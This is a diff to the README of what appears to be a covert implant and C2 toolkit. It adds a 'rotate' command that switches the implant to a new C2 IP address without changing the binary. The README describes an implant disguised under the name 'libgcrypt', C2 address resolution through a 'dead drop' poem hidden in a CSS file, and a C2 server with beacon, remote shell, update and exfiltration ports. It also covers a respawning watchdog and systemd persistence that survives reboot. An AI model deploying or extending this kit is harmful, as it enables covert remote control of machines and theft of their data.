@@ -15,8 +15,9 @@
 git clone https://github.com/jestermoon01/podamn.git
 cd podamn
 chmod +x libgcrypt run-in-kali.sh
-./run-in-kali.sh resolve   # -> 92.119.165.74 fresh
-./run-in-kali.sh           # full loop: local dead drop + beacon every 5s
+./run-in-kali.sh resolve      # -> 92.119.165.74 fresh
+./run-in-kali.sh              # full loop: local dead drop + beacon every 5s
+./run-in-kali.sh rotate glass # one word -> C2 92.119.165.201 (binary unchanged)
 ```
 
 `run-in-kali.sh` aliases the resolved C2 (`92.119.165.74`) onto `lo`, starts a
@@ -46,7 +47,7 @@ Details in `README-KALI.md`.
 | `dash.css` | The published dead-drop poem. |
 | `dropbox_server.py` | Serves `dash.css` on `127.0.0.1:8081`. |
 | `c2_server.py` | Operator side: beacon (3778), shell (5001), update (5002), exfil (9999). |
-| `run-in-kali.sh` | Runner: `fg` (default), `bg`, `supervise`, `stop`, `status`, `resolve`. |
+| `run-in-kali.sh` | Runner: `fg` (default), `bg`, `supervise`, `stop`, `status`, `resolve`, `rotate`. |
 | `watchdog.sh` | Respawn loop used by `bg` (relaunches the implant 2 s after it dies). |
 | `persist.sh` | Install/uninstall a systemd unit (`Restart=always`, survives reboot). |
 | `build-libgcrypt.sh` | Rebuild the ELF natively in Kali. |
